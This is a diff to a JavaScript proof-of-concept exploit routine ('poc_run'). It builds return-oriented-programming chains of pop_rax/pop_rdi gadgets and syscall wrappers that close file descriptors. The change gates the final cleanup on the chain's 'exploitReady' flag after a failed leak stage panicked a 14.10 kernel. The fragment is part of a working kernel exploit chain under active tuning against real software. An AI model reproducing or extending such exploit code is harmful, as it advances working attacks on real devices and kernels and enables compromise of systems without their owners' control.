@@ -1177,7 +1177,12 @@ function poc_run() {
         for (let i = 0; i < n; i++) raw.push(t.pop_rax, 6, t.pop_rdi, q.cleanupCur + i, t.syscall_wrapper);
         calls.push({ raw, tag: 'closeBatch' });
       }
-      if (R === P749_ROUNDS - 1) {
+      // 2026-12-19 LNKtwo/.59-bench panic guard: the init-fd cleanup closes panicked
+      // the 14.10 kernel (operator-confirmed reboot at 23:04) when the leak stage
+      // failed (leak=none -> exploitReady=false -> the fd readbacks unverified).
+      // Gate the cleanup closes on the chain's own readiness flag — the working-path
+      // behavior (exploitReady=true) is unchanged.
+      if (R === P749_ROUNDS - 1 && q.exploitReady) {
         const init = [q.gcFd, q.shmFd, q.shm2Fd, q.xferFd, q.sv0, q.sv1, q.zeroFd];
         const seen = {}; let ci = 0;
         for (const fd of init) {
